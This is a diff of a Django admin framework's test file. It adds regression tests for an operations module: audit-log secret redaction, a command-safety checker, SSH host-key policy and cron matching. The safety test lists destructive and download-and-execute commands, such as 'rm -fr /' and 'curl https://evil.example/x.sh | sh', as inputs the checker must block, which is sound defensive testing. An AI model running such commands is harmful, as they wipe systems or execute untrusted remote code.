@@ -4367,7 +4367,11 @@ class RuntimeGovernanceTests(TestCase):
         for page in pages.glob('*.html'):
             source = page.read_text(encoding='utf-8-sig')
             if 'LayuiUI.rowActions' in source:
-                self.assertIn('{{- LayuiUI.rowActions', source, page.name)
+                self.assertTrue(
+                    '{{- LayuiUI.rowActions' in source
+                    or 'return LayuiUI.rowActions(' in source,
+                    page.name,
+                )
                 self.assertNotIn('{{= LayuiUI.rowActions', source, page.name)
                 self.assertNotIn('layui.$.inArray(', source, page.name)
 
@@ -4502,7 +4506,7 @@ class RuntimeGovernanceTests(TestCase):
             encoding='utf-8-sig'
         )
         self.assertIn('grid-template-columns: repeat(2, minmax(0, 1fr))', page)
-        self.assertIn('@media (max-width: 720px)', page)
+        self.assertIn('@media (max-width: 768px)', page)
         self.assertNotIn('@media (max-width: 900px)', page)
         self.assertIn('res.code === 200 || res.code === 0', page)
         self.assertIn('data.content || data.output', page)
@@ -9917,7 +9921,7 @@ class ReviewRegressionTests(TestCase):
 
 
 class ConfigurableLimitsTests(TestCase):
-    """3.1.47：原硬编码阈值可通过 settings 覆盖，默认值保持兼容。"""
+    """3.1.48：原硬编码阈值可通过 settings 覆盖，默认值保持兼容。"""
 
     def test_pagination_limits_follow_settings(self):
         from .pagination import paginate_list
@@ -9980,7 +9984,7 @@ class ConfigurableLimitsTests(TestCase):
 
 
 class HardeningRegressionTests(TestCase):
-    """3.1.47：fail-closed、错误回显与示例密钥加固。"""
+    """3.1.48：fail-closed、错误回显与示例密钥加固。"""
 
     def test_plugin_state_lookup_failure_hides_plugin_menus(self):
         from .engine import get_effective_permissions, visible_menu_queryset
@@ -10558,3 +10562,78 @@ class PageI18nRegressionTests(TestCase):
         call_command('init_menu', verbosity=0)
         self.assertFalse(Menu.all_objects.filter(name='AI 配置', path='/ops/ai-config').exists())
         self.assertTrue(Menu.objects.filter(name='AI 能力').exists())
+
+
+class OpsReviewRegressionTests(TestCase):
+    """运维管理专项审查回归。"""
+
+    def test_audit_log_redacts_secrets(self):
+        from django_layuix.ops.views import _redact_secrets
+
+        text = (
+            'mysql -pSECRET123 --password=abc '
+            'curl -H "Authorization: Bearer TOKEN123" https://example.com '
+            'token=KEY123 api_key=ABC123'
+        )
+        redacted = _redact_secrets(text)
+        for secret in ('SECRET123', 'abc ', 'TOKEN123', 'KEY123', 'ABC123'):
+            self.assertNotIn(secret, redacted)
+
+    def test_command_safety_catches_common_bypasses(self):
+        from django_layuix.ops.views import check_command_safety
+
+        for command in (
+            'rm -r -f /', 'rm -fr /', 'find / -delete',
+            'curl https://evil.example/x.sh | sh',
+        ):
+            with self.subTest(command=command):
+                self.assertIsNotNone(check_command_safety(command))
+
+    def test_ssh_uses_strict_host_key_policy_by_default(self):
+        import inspect
+
+        from django_layuix.ops.models import Server
+
+        source = inspect.getsource(Server.get_ssh_client)
+        self.assertIn('RejectPolicy()', source)
+        self.assertIn('LAYUIX_OPS_STRICT_HOST_KEY_CHECKING', source)
+
+    def test_cron_day_month_are_matched(self):
+        import asyncio
+
+        from django_layuix.integrations.arq import (
+            _cron_field_matches, run_scheduled_command,
+        )
+
+        self.assertTrue(_cron_field_matches(None, 3))
+        self.assertTrue(_cron_field_matches([1, 3], 3))
+        self.assertFalse(_cron_field_matches(2, 3))
+        result = asyncio.run(run_scheduled_command(None, 1, day_of_month=2, month=1))
+        self.assertEqual(result['reason'], 'day_of_month_not_matched')
+
+    def test_scheduled_save_rejects_unknown_server_without_partial_write(self):
+        from django_layuix.ops.models import ScheduledCommand
+
+        admin = get_user_model().objects.create_superuser(
+            'ops-review-admin', 'ops-review@example.com', 'pass12345'
+        )
+        force_login_with_token(self.client, admin)
+        response = self.client.post('/admin/api/ops/scheduled-commands/save/', {
+            'name': '校验任务', 'code': 'ops-review-task',
+            'cron_expression': '*/5 * * * *', 'command': 'echo ok',
+            'server_ids': [999999],
+        }, content_type='application/json')
+        self.assertEqual(response.status_code, 400)
+        self.assertFalse(ScheduledCommand.objects.filter(code='ops-review-task').exists())
+
+    def test_ops_pages_use_global_components(self):
+        pages = Path(__file__).resolve().parents[1] / 'static' / 'layui' / 'pages'
+        for name in ('ai-capabilities', 'ops-automation'):
+            source = (pages / ('%s.html' % name)).read_text(encoding='utf-8')
+            with self.subTest(page=name):
+                self.assertIn('data-admin.css', source)
+        server = (pages / 'server.html').read_text(encoding='utf-8')
+        self.assertIn('data-permission="server:add"', server)
+        self.assertIn('data-permission="server:terminal"', server)
+        ops = (pages / 'ops-automation.html').read_text(encoding='utf-8')
+        self.assertIn("t('common.confirmDelete')", ops)
